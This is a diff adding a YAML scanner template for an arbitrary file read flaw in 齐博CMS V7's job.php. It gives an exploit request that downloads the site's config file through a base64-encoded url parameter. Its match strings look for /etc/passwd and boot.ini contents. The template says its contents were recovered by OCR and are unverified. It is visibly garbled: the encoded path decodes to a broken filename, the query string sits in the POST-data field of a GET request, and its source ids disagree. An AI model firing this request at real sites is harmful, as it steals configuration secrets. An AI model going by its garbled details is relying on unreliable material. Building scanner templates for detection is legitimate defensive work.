@@ -1,0 +1,118 @@
+Id:
+VulnIde: 'vuln-Tss-20606'
+Name: '齐博CMS_V7_job.php_任意文件读取漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/do/job.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+      /do/job.php?job=download&url=ZGF0YS9jb25maWcucGg8
+    Remark: 'OCR 语料请求（图片识别，可能有误差）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 40
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】齐博CMS_V7_job.php_任意文件读取漏洞
+  【文章关键词】齐博CMS_V7_job.php_任意文件读取漏洞
+  
+  【复现要点（OCR 语料节选，联合文章上下文判读）】
+  --- img 1743602753775690.png ---
+  齐博软件
+  主页
+  门户系统
+  购买产品
+  系统下载
+  模块下载
+  技术联盟
+  关于我们
+  技术支持
+  3HVMLX0S O00
+  WWWPHP1GELCOM
+  零售新模式，全民团长，全民分销
+  解决企业营销痛点，更贴合社交营销
+  HK安全小屋
+  点击查看详情
+  --- img 1743602754757415.png ---
+  /do/job.php?job=download&url=ZGF0YS9jb25maWcucGg8
+  HK安全小屋
+  config.ph
+  已完成一9.4KB
+  
+  【判定依据】响应出现语料截图中的特征（OCR 识别，可能有误差）即判定。
+  【语料来源】xsssql 图片 OCR（xsssql/aid-41754）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=141754
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 齐博CMS_V7_job.php_任意文件读取漏洞
+    Description: |
+      【语料描述】齐博CMS_V7_job.php_任意文件读取漏洞
+      【文章关键词】齐博CMS_V7_job.php_任意文件读取漏洞
+      
+      【复现要点（OCR 语料节选，联合文章上下文判读）】
+      --- img 1743602753775690.png ---
+      齐博软件
+      主页
+      门户系统
+      购买产品
+      系统下载
+      模块下载
+      技术联盟
+      关于我们
+      技术支持
+      3HVMLX0S O00
+      WWWPHP1GELCOM
+      零售新模式，全民团长，全民分销
+      解决企业营销痛点，更贴合社交营销
+      HK安全小屋
+      点击查看详情
+      --- img 1743602754757415.png ---
+      /do/job.php?job=download&url=ZGF0YS9jb25maWcucGg8
+      HK安全小屋
+      config.ph
+      已完成一9.4KB
+      
+      【判定依据】响应出现语料截图中的特征（OCR 识别，可能有误差）即判定。
+      【语料来源】xsssql 图片 OCR（xsssql/aid-41754）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-41754, OCR)
+    Description: |
+      [Corpus-OCR] Arbitrary File Read / Path Traversal (xsssql aid-41754). Probe request and match features are recovered via OCR from corpus screenshots; OCR errors are possible, treat results as low-confidence.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
